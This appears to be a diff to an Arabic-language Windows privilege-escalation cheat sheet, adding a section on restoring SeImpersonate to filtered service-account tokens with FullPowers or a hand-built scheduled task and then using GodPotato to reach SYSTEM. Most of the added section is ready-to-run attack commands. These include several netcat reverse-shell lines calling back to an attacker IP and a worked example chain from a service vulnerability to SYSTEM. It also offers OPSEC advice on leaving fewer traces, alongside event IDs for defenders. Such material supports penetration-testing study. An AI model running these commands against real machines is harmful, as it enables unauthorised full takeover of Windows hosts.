@@ -908,6 +908,96 @@ sudo socat tcp-listen:135,reuseaddr,fork tcp:<VICTIM_IP>:9999
 
 ---
 
+## سيناريو: الـ SeImpersonate مش موجود (Restricted Token) ← FullPowers ← Potato
+
+[![GitHub](https://img.shields.io/badge/GitHub-itm4n%2FFullPowers-181717?logo=github)](https://github.com/itm4n/FullPowers)
+
+📌 **الموقف:** وصلت لـ shell بحساب `LOCAL SERVICE` أو `NETWORK SERVICE`، ومستني تلاقي SeImpersonatePrivilege عشان تشغّل Potato، بس `whoami /priv` بيطلع privilege أو اتنين بس. الحساب نفسه من حقه الـ privilege، لكن الـ service متظبطة تشتغل بـ **token متفلتر** (privileges أقل من الافتراضي)، والـ shell بتاعك ورث الـ token ده.
+
+```mermaid
+flowchart TD
+    A[Shell بحساب LOCAL SERVICE<br/>أو NETWORK SERVICE] --> B{SeImpersonate موجود<br/>في whoami /priv ؟}
+    B -- أيوه --> P[Potato<br/>GodPotato / PrintSpoofer]
+    B -- لأ: token متفلتر --> F[FullPowers أو scheduled task<br/>بنفس الحساب]
+    F --> N[Process جديد بالـ privileges الافتراضية<br/>ومعاها SeImpersonate]
+    N --> P
+    P --> S[NT AUTHORITY\SYSTEM]
+```
+
+📌 **ليه الـ Task Scheduler بيرجّعها:** أي حساب يقدر يعمل scheduled task لنفسه. الـ process بتاع الـ task بيبدأ من خدمة Task Scheduler، مش من الـ service المتفلترة، فبياخد الـ privileges الافتراضية للحساب. الاستثناء هو **SeImpersonate**: مبترجعش غير لو الـ task طلبتها بالاسم في `RequiredPrivileges`.
+
+#### 1) اتأكد إن دي حالتك
+
+```powershell
+whoami                    # لازم local service أو network service
+whoami /priv              # SeImpersonatePrivilege مش في القايمة خالص
+
+# هات اسم الـ service من الـ PID بتاع الـ process، وشوف الـ privileges المسموحة ليها
+tasklist /svc /fi "PID eq <PID>"
+sc.exe qprivs <SERVICE_NAME>
+```
+
+مثال على token متفلتر:
+
+```text
+Privilege Name          Description              State
+======================= ======================== =======
+SeChangeNotifyPrivilege Bypass traverse checking Enabled
+SeCreateGlobalPrivilege Create global objects    Enabled
+```
+
+📌 **ملاحظة:** فرّق بين **Disabled** و**مش موجود**. لو SeImpersonate مكتوب قدامه `Disabled` يبقى هو معاك، وشغّل الـ Potato على طول. السيناريو ده للحالة اللي السطر نفسه مش ظاهر فيها.
+
+#### 2) رجّع الـ privileges بـ FullPowers
+
+```powershell
+# shell تفاعلي في نفس الـ console
+.\FullPowers.exe
+
+# لو معاك reverse shell: افتح واحد جديد واخرج
+.\FullPowers.exe -c "C:\Users\Public\nc64.exe <IP> <PORT> -e cmd" -z
+```
+
+📌 **الشرح:** `-c` الأمر اللي يشتغل بالـ token الجديد (الافتراضي `cmd.exe`)، و`-z` يعمل الـ process ويخرج من غير تفاعل، و`-x` يحاول ياخد مجموعة privileges أوسع (ممكن يفشل مع `NETWORK SERVICE`)، و`-v` للـ debugging. الـ privileges بترجع في **الـ process الجديد بس**، والـ shell القديم بيفضل متفلتر، فكمّل من الجديد.
+
+#### 3) نفس الفكرة يدوي من غير FullPowers
+
+```powershell
+$privs = "SeAssignPrimaryTokenPrivilege","SeIncreaseQuotaPrivilege","SeImpersonatePrivilege","SeChangeNotifyPrivilege","SeCreateGlobalPrivilege"
+# لو إنت NETWORK SERVICE: خلي الـ UserId يبقى "NT AUTHORITY\NETWORKSERVICE"
+$principal = New-ScheduledTaskPrincipal -UserId "LOCALSERVICE" -LogonType ServiceAccount -RequiredPrivilege $privs
+$action = New-ScheduledTaskAction -Execute "C:\Users\Public\nc64.exe" -Argument "<IP> <PORT> -e cmd"
+
+Register-ScheduledTask -TaskName "<TASK_NAME>" -Action $action -Principal $principal
+Start-ScheduledTask -TaskName "<TASK_NAME>"
+
+# بعد ما الـ shell يوصل
+Unregister-ScheduledTask -TaskName "<TASK_NAME>" -Confirm:$false
+```
+
+📌 **الشرح:** السطر المهم هو `-RequiredPrivilege`. من غيره هترجع privileges زي SeAssignPrimaryToken، بس من غير SeImpersonate.
+
+#### 4) اتأكد وكمّل لـ SYSTEM
+
+```powershell
+# في الـ shell الجديد
+whoami /priv              # دلوقتي SeImpersonatePrivilege ظاهر
+.\GodPotato-NET4.exe -cmd "cmd /c whoami"
+.\GodPotato-NET4.exe -cmd "C:\Users\Public\nc64.exe <IP> <PORT2> -e cmd"
+```
+
+من هنا إنت في سيناريو SeImpersonate العادي: اختار الـ Potato المناسب لإصدار الويندوز من الجدول اللي فوق.
+
+⚠️ **حدود السيناريو:** FullPowers معمول لـ `LOCAL SERVICE` و `NETWORK SERVICE` بس. مش ليوزر عادي، لأن الـ task بترجّع اللي الحساب أصلًا من حقه ومبتزودش عليه. ولو الأداة فشلت، شوف الأول الحساب يقدر يسجّل task ولا لأ.
+
+🕵️ **OPSEC:** 🟡 لو عملتها يدوي ومسحت الـ task، و🔴 لو نزّلت FullPowers و Potato على الـ disk لأنهم أدوات معروفة. إنشاء الـ task بيتسجل كـ **4698** ومسحها **4699** (لو auditing الـ Other Object Access Events شغال)، وكمان **106** و **141** في `Microsoft-Windows-TaskScheduler/Operational`. وللـ blue team: حساب service بيسجّل task لنفسه وبعدها يظهر process كـ SYSTEM حاجة تستاهل alert.
+
+> 🧪 **مثال تطبيقي:** ثغرة في خدمة UPnP Device Host (`upnphost`) ادّتنا shell كـ `nt authority\local service` ← `whoami /priv` فيه `SeChangeNotifyPrivilege` و `SeCreateGlobalPrivilege` بس ← `FullPowers.exe -c "C:\Users\Public\nc64.exe <IP> <PORT> -e cmd" -z` ← shell جديد فيه `SeImpersonatePrivilege  Enabled` ← `GodPotato-NET4.exe -cmd "cmd /c whoami"` ← `nt authority\system`.
+
+🔗 **المصادر:** [FullPowers (itm4n)](https://github.com/itm4n/FullPowers)، [Give Me Back My Privileges! Please? (itm4n)](https://itm4n.github.io/localservice-privileges/)، [HackTricks – Abusing Tokens](https://hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/privilege-escalation-abusing-tokens.html)
+
+---
+
 ## SeBackupPrivilege
 
 ```powershell
@@ -1931,7 +2021,7 @@ whoami /priv              # privileges قليلة (من غير SeImpersonate م�
 .\FullPowers.exe -c "C:\Users\Public\nc64.exe <IP> <PORT> -e cmd" -z
 ```
 
-📌 **الشرح:** لو بقيت `LOCAL SERVICE` أو `NETWORK SERVICE` بس الـ service اتعملت بـ privileges محدودة (من غير SeImpersonate)، **FullPowers** بيعمل scheduled task بنفس الحساب — والـ task بياخد **كل الـ privileges الافتراضية** للحساب ده (بما فيها **SeImpersonate** و **SeAssignPrimaryToken**). بعدها تستخدم Potato ← SYSTEM.
+📌 **الشرح:** لو بقيت `LOCAL SERVICE` أو `NETWORK SERVICE` بس الـ service اتعملت بـ privileges محدودة (من غير SeImpersonate)، **FullPowers** بيعمل scheduled task بنفس الحساب وبيطلب فيه **الـ privileges الافتراضية** للحساب ده بالاسم (ومنها **SeImpersonate** و **SeAssignPrimaryToken**). بعدها تستخدم Potato ← SYSTEM. الخطوات كاملة في سيناريو الـ Restricted Token في القسم 6.
 
 > 🧪 **مثال تطبيقي:** بعد UAC bypass عندنا cmd **High** كـ local admin، بس `lsadump::secrets` محتاج SYSTEM ← `PsExec64.exe -accepteula -s -i cmd.exe` ← `whoami` = `nt authority\system` ← `lsadump::secrets` و `lsadump::sam`. أهدى بديل: scheduled task واحد مؤقت كـ SYSTEM وامسحه بعدها.
 
